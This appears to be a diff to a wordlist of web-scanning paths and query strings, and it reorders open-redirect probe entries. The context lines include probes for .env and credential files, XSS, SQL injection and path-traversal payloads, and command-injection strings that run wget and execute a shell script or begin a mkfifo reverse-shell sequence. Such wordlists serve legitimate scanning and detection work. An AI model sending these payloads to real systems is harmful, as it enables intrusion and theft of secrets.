@@ -1564,9 +1564,11 @@ $(pwd)/.env.production
 ?a=%3Cscript%3Ealert%28%22XSS%22%29%3B%3C%2Fscript%3E&b=UNION+SELECT+ALL+FROM+information_schema+AND+%27+or+SLEEP%285%29+or+%27&c=..%2F..%2F..%2F..%2Fetc%2Fpasswd
 ?id=<script>alert(1)</script>
 ?nx=@@
+?redirect=http://testdomain.com
 ?rest_route=%2Fbatch%2Fv1
 ?rest_route=/batch%2Fv1
 ?rest_route=/batch/v1
+?url=http://testdomain.com
 @fs/.env?raw??
 Admin_Files/
 AndroidManifest.xml
@@ -1662,6 +1664,7 @@ assets/app.js
 assets/configs.json
 assets/index.min.js
 assets/other/service-account-credentials.json
+auth?url=http://testdomain.com
 aws-codecommit
 azure-pipelines.yml
 azure.yaml
@@ -1812,6 +1815,7 @@ gemini.json
 gitlab-ci/.env
 global.asa
 go.mod
+go?url=http://testdomain.com
 goform/setUsbUnload
 google-ai.json
 google/service-account.json
@@ -1884,6 +1888,7 @@ name/.env
 nbproject/
 netlify.toml
 new-js/.env
+next?next=http://testdomain.com
 nginx.conf
 nmaplowercheck1792956439
 nmaplowercheck1792956465
@@ -1896,6 +1901,7 @@ openai.config
 opencart/.env
 opencode.json
 orientdb-client/.env
+out.php?url=http://testdomain.com
 packages/web/.env
 pages/.env
 pbxapi/authenticate
@@ -1978,9 +1984,17 @@ public/.env.test
 public/.env.uat
 public/config.js
 public/static/favicon.png
+r?url=http://testdomain.com
 rails/info/properties
 readme.html
 redfish/v1/
+redirect-to?url=http://testdomain.com
+redirect.php?goto=http://testdomain.com
+redirect.php?u=http://testdomain.com
+redirect.php?url=http://testdomain.com
+redirect///testdomain.com
+redirect/?url=http://testdomain.com
+redirect?url=http://testdomain.com
 redis.conf
 resources/docker/rabbitmq/.env
 rest/logout
@@ -2072,6 +2086,7 @@ themes/.env
 tiedostot/.env
 typo3/.env
 uploads/
+url?url=//testdomain.com
 urlmem-app/.env
 userportal/webpages/myaccount/login.jsp
 v1/graphql
@@ -2494,7 +2509,6 @@ $(pwd)/.env.staging
 ?path=../../../../../../var/www/html/wp-config.php
 ?pp=enable&pp=env
 ?pp=env&pp=env
-?redirect=http://testdomain.com
 ?rest_route=/pm/v2/projects/1/update
 ?target=/config/.env
 ?target=/var/www/html/.env
@@ -2505,7 +2519,6 @@ $(pwd)/.env.staging
 ?url=/home/user/.env
 ?url=/var/www/.env
 ?url=file:/var/www/html/.env
-?url=http://testdomain.com
 @fs/app/.env?raw??
 @fs/root/.env?raw??
 ADMIN/.env
@@ -2985,7 +2998,6 @@ assets/pubspec.yaml
 auth/admin/main/console/config
 auth/admin/master/console/config
 auth/auth.json
-auth?url=http://testdomain.com
 authentication/auth.json
 aws-bedrock.config
 aws-bedrock.env
@@ -3611,7 +3623,6 @@ global.asax
 glpi/status.php
 glpi2/status.php
 go.sum
-go?url=http://testdomain.com
 goform/WriteFacMac
 goform/exeCommand
 goform/fast_setting_wifi_set
@@ -3916,7 +3927,6 @@ nbproject/project.properties
 nest/.env
 netlify/.env
 news-app/.env
-next?next=http://testdomain.com
 nginx_status
 niffler-frontend/.env
 nmaplowercheck1795228276
@@ -3965,7 +3975,6 @@ ops/vagrant/.env
 option/.env
 order/%252eenv
 order/.env
-out.php?url=http://testdomain.com
 out/.env
 outputs/.env
 ovh-backups.json
@@ -4146,7 +4155,6 @@ qsr_server/device/getThumbnail?sourceUri=\'+-%3Brm%2B%2Ftmp%2Ff%3Bmkfifo%2B%2Ftm
 query
 question2/.env
 qv-frontend/.env
-r?url=http://testdomain.com
 rEaCt/.EnV
 rabbitmq-cluster/.env
 radio/application/configs/application.ini
@@ -4159,13 +4167,6 @@ react/.env.jpg
 react_todo/.env
 readme.txt
 recentservers.xml
-redirect-to?url=http://testdomain.com
-redirect.php?goto=http://testdomain.com
-redirect.php?u=http://testdomain.com
-redirect.php?url=http://testdomain.com
-redirect///testdomain.com
-redirect/?url=http://testdomain.com
-redirect?url=http://testdomain.com
 redmine/config/configuration.yml
 redmine/config/environment.rb
 redmine/config/initializers/secret_token.rb
@@ -4547,7 +4548,6 @@ update.sh
 upfiles/.env
 upload.sh
 uploads/auth.json
-url?url=//testdomain.com
 user.cgi
 user.cgi?NDDNS_ENABLE=1&DDNS_WILDCARD=1&DDNS_BACKUP_MX=0&SERVICE=ddns&DDNS_PROVIDER=0&DDNS_TYPE=0&DDNS_HOST=`cd${IFS}/tmp;rm${IFS}-rf${IFS}wget.sh;wget${IFS}http://127.0.0.1/wget.sh;busybox${IFS}wget${IFS}http://127.0.0.1/wget.sh;sh${IFS}wget.sh${IFS}arris;`
 user.ini
